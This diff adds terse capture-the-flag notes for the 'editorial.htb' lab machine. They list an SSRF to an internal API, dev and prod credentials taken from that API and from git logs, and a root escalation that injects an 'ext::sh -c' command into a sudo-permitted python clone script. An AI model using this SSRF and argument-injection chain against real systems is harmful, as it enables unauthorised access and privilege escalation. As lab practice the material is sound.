@@ -1,0 +1,18 @@
+editorial.htb
+/about, /upload
+--> ssrf
+http://127.0.0.1:5000/api/latest/metadata/messages/authors
+--> static/uploads/a2a87804-c52a-4203-97a6-dec548e964d1
+nUsername: dev
+Password: dev080217_devAPI!@
+dev$ cat apps/.git/logs/HEAD
+--> 1e84a036b2f33c59e2390730699a488c65643d28
+dev$ git show 1e84a036b2f33c59e2390730699a488c65643d28
+
+Username: prod
+Password: 080217_Producti0n_2023!@
+prod$ sudo -l
+--> (root) /usr/bin/python3 /opt/internal_apps/clone_changes/clone_prod_change.py *
+
+prod$ echo "" > root.txt
+prod$ sudo /usr/bin/python3 /opt/internal_apps/clone_changes/clone_prod_change.py "ext::sh -c cat% /root/root.txt% >% /home/prod/root.txt"
